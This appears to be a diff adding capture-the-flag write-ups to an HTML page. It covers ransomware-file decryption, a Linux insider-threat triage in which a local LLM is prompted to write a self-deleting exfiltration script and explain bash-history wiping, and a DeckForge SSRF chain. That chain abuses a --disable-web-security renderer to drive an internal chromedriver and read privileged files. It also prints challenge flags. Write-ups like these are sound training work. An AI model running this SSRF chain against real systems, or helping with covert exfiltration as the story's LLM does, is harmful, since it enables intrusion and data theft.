+      <li><b>Read the dropper's key derivation.</b> The HTA's VBScript builds a PowerShell one-liner: password <code>Fx7mK9vL2nQ4wPz!</code> padded/truncated to 32 bytes as the AES key, and <code>IV = MD5(COMPUTERNAME + USERNAME)</code> &mdash; both values recoverable from the <code>SYSTEM</code>/<code>SOFTWARE</code> registry hives in the image (<code>DESKTOP-KLPAT9O</code>, <code>jmartin</code> &mdash; also legible in the ransom note's unique ID, <code>LOCK-DESKTOP-KLPAT9O-JM-...</code>).</li>
+      <li><b>Decrypt the encrypted documents.</b> AES-256-CBC with that key/IV over every <code>*.enc</code> file under <code>EncryptedFiles/</code> recovers the original Documents folder &mdash; project notes, budgets, meeting minutes.</li>
+      <li><b>Find the planted credential.</b> <code>Financial/Q3_auth_memo.txt</code> contains a "portal access code," described in-memo as Base64-encoded. Decoding it is the flag.</li>
+    </ol>
+
+    <h3 class="sub">Key recovery &amp; decrypt</h3>
+    <pre><code>pw  = "Fx7mK9vL2nQ4wPz!"
+key = pw.ljust(32).encode()[:32]
+iv  = md5(("DESKTOP-KLPAT9O" + "jmartin").encode()).digest()
+
+ct = open("Q3_auth_memo.txt.enc", "rb").read()
+pt = AES.new(key, AES.MODE_CBC, iv).decrypt(ct)
+pt = pt[:-pt[-1]]   <span class="tok-c"># strip PKCS7 padding</span>
+
+<span class="tok-c"># memo body ends with:</span>
+<span class="tok-c"># QkhGbGFnWXtkM2YzbmQzcl9xdTRyNG50MW4zX3IzYzB2M3J5XzIwMjZ9</span>
+print(base64.b64decode(b"QkhGbGFnWXtkM2YzbmQzcl9xdTRyNG50MW4zX3IzYzB2M3J5XzIwMjZ9"))</code></pre>
+
+    <div class="flagbox">
+      <span class="lbl">Flag</span>
+      <code>BHFlagY&#123;d3f3nd3r_qu4r4nt1n3_r3c0v3ry_2026&#125;</code>
+    </div>
+    <p class="note">Evidence and working files: <code>Forensice/Qfact/work/</code> (<code>defender-dump.py</code> for quarantine recovery, <code>decrypted/</code> for the recovered Documents folder). Key/IV derivation re-verified directly against <code>Q3_auth_memo.txt.enc</code> before publishing this entry.</p>
+  </section>
+
+  <!-- ================= WHISPER ================= -->
+  <section class="case" id="whisper">
+    <div class="case-meta"><span class="cat">Forensics</span><span class="dot"></span><span>Linux triage &middot; insider threat &middot; local-LLM chat log</span></div>
+    <h2 class="entry-title">Whisper</h2>
+
+    <div class="summary">
+      <p>A full triage of a Linux workstation (<code>dev-workstation</code>, user <code>dwright</code>) running a local <a href="https://ollama.com" target="_blank" rel="noopener">Ollama</a> model. The story is an insider using the local LLM as an accomplice: its chat history (<code>~/.ollama/history</code>) walks step by step from ordinary dev questions into "write a script that AES-zips every CSV in a directory, uploads it, then deletes itself," and finally "how do I clean my bash history so there's no trace." <code>.bash_history</code> is indeed empty.</p>
+      <p>What survives despite the cleanup: the script only made it to <code>~/.local/share/Trash/files/</code>, not actually shredded, and the resulting archive sits renamed as an innocuous file inside <code>~/.cache/fontconfig/</code>. The chat log itself plants a decoy &mdash; the password it discusses in plain text does not open the archive; the recovered script shows why.</p>
+    </div>
+
+    <h3 class="sub">Steps</h3>
+    <ol class="steps">
+      <li><b>Read the local LLM's memory.</b> <code>~/.ollama/history</code> is a plaintext prompt log. Late in the session it shifts from legitimate dev questions to explicit exfiltration requests, including a password typed directly into the chat: <code>Gr33nF0x42!D1amond</code>.</li>
+      <li><b>Recover the deleted script.</b> The prompt asked the model to "delete the script after successful execution," but the operator only trashed it: <code>~/.local/share/Trash/files/cache_mgr.py</code> is intact and readable.</li>
+      <li><b>Spot the decoy.</b> The script never uses the chat password directly. It reads a <code>CACHE_KEY</code> environment variable and derives the real archive password as <code>blake2b(raw_key, digest_size=32).hexdigest()[:20]</code> &mdash; so the password spoken aloud to the LLM is one hash away from the one that actually matters.</li>
+      <li><b>Locate the archive.</b> The script's output path is <code>~/.cache/fontconfig/session.zip</code> &mdash; a plausible-looking cache file that is, in fact, an AES-encrypted ZIP (confirmed via <code>unzip -l</code>: five CSVs, ~1&nbsp;MB uncompressed).</li>
+      <li><b>Derive the real password and decrypt.</b> Feed the chat's decoy password through the script's own derivation to get the actual archive password, then open it with <code>pyzipper</code>.</li>
+      <li><b>Find the planted credential.</b> Among the exfiltrated CSVs, <code>internal_api_keys.csv</code> has a <code>master_vault</code> row whose "key" is Base64 &mdash; decoding it is the flag.</li>
+    </ol>
+
+    <h3 class="sub">Password derivation &amp; decrypt</h3>
+    <pre><code><span class="tok-c"># from the recovered cache_mgr.py:</span>
+<span class="tok-c">#   ARCHIVE_PASSWORD = blake2b(raw_key, digest_size=32).hexdigest()[:20]</span>
+<span class="tok-c"># raw_key is the password the operator typed into the Ollama chat</span>
+import hashlib, pyzipper
+
+raw_key = "Gr33nF0x42!D1amond"          <span class="tok-c"># from ~/.ollama/history &mdash; doesn't open the zip directly</span>
+pw = hashlib.blake2b(raw_key.encode(), digest_size=32).hexdigest()[:20].encode()
+
+z = pyzipper.AESZipFile(os.path.expanduser("~/.cache/fontconfig/session.zip"))
+z.pwd = pw
+z.extractall("out/")
+
+<span class="tok-c"># internal_api_keys.csv, row "master_vault":</span>
+<span class="tok-c"># QkhGbGFnWXtsMGM0bF8wbGw0bTRfbGxtX2Y0cjNuNTFjNV8yMDI2fQ==</span></code></pre>
+
+    <div class="flagbox">
+      <span class="lbl">Flag</span>
+      <code>BHFlagY&#123;l0c4l_0ll4m4_llm_f4r3n51c5_2026&#125;</code>
+    </div>
+    <p class="note">Evidence: <code>Forensics/extracted/whisper_evidence/</code> (BlackHAT copy) &mdash; key artifacts at <code>home/dwright/.ollama/history</code>, <code>home/dwright/.local/share/Trash/files/cache_mgr.py</code>, and <code>home/dwright/.cache/fontconfig/session.zip</code>. Password derivation re-verified by decrypting the archive directly before publishing this entry.</p>
+  </section>
+
+  <!-- ================= DECKFORGE ================= -->
+  <section class="case" id="deckforge">
+    <div class="case-meta"><span class="cat">Web</span><span class="dot"></span><span>SSRF &middot; headless-Chrome renderer &middot; WebDriver protocol abuse</span></div>
+    <h2 class="entry-title">DeckForge</h2>
+
+    <div class="summary">
+      <p>The app renders untrusted HTML server-side through its own headless-Chrome process, running as a locked-down <code>app</code> user whose filesystem access is walled off with <code>0700</code> directory permissions &mdash; standard containment for an HTML-to-something renderer. But the container also runs a second, separate Chrome automation stack for its own internal tooling: a helper <code>chromedriver</code>, owned by a different, less-restricted user (<code>runner</code>), listening on localhost on a port randomized somewhere in <code>38560&ndash;38567</code>.</p>
+      <p>The renderer's Chrome instance launches with <code>--disable-web-security</code> (needed for whatever the app legitimately renders), which means any page it renders can issue cross-origin <code>fetch()</code> calls with no CORS restriction at all &mdash; including straight into that internal chromedriver's plaintext WebDriver HTTP API. That turns the render-my-HTML feature into a same-host SSRF primitive against a completely different, more privileged automation session.</p>
+    </div>
+
+    <h3 class="sub">Steps</h3>
+    <ol class="steps">
+      <li><b>Find the internal chromedriver.</b> It listens on localhost only, on one port out of a small randomized range (<code>38560&ndash;38567</code>) &mdash; narrow enough to sweep from inside the rendered page itself.</li>
+      <li><b>Reach it via SSRF.</b> Because the renderer's own Chrome runs with <code>--disable-web-security</code>, a <code>&lt;script&gt;</code> inside the submitted HTML can <code>fetch()</code> that internal port directly, no proxy or redirect needed.</li>
+      <li><b>Open a new WebDriver session.</b> <code>POST /session</code> against the chromedriver spawns a brand-new, fully separate Chrome process &mdash; one that starts with the app's own working launch flags (<code>--headless --disable-gpu --single-process --no-zygote --no-sandbox --disable-dev-shm-usage --window-size=1280,720 --no-first-run --disable-crashpad --disable-crash-reporter --remote-debugging-pipe</code>, binary <code>/usr/bin/chromium</code>) so it boots cleanly instead of crashing.</li>
+      <li><b>Recover the session ID.</b> Poll <code>GET /sessions</code> until the new session finishes booting and its ID appears.</li>
+      <li><b>Navigate as the more-privileged user.</b> That new Chrome process runs as <code>runner</code>, not <code>app</code> &mdash; so it isn't blocked by the <code>0700</code> directory permissions that wall off the renderer's own filesystem access. Point the session at <code>file:///runner/</code> and it returns a directory listing.</li>
+      <li><b>Read the flag.</b> The listing includes <code>flag_10d908ead7.txt</code>; navigating the session to it and pulling the rendered document source gives the flag text directly.</li>
+    </ol>
+
+    <h3 class="sub">SSRF &rarr; session hijack</h3>
+    <pre><code><span class="tok-c">// from inside the untrusted HTML the app renders:</span>
+<span class="tok-c">// the renderer's own Chrome allows this fetch cross-origin (--disable-web-security)</span>
+const base = `http://127.0.0.1:${port}`;  <span class="tok-c">// port swept over 38560-38567</span>
+
+const res = await fetch(`${base}/session`, {
+  method: "POST",
+  body: JSON.stringify({ capabilities: {} }),
+});
+<span class="tok-c">// poll GET /sessions until the new session (as user `runner`) finishes booting</span>
+<span class="tok-c">// then drive it to file:///runner/ -&gt; flag_10d908ead7.txt -&gt; read document source</span></code></pre>
+
+    <div class="flagbox">
+      <span class="lbl">Flag</span>
+      <code>BHFlagY&#123;a8a7eff5fdf494fa4637c2050eaafc5e&#125;</code>
+    </div>
+    <p class="note">Solved and reported by the operator directly &mdash; no local challenge files or solve script exist in this workspace, so this entry is written from the operator's own account of the exploit chain rather than independently re-verified here.</p>
+  </section>
+
+  <footer class="close">
+    Compiled from local solve artifacts &middot; source paths noted per entry
+  </footer>
+
+</div>
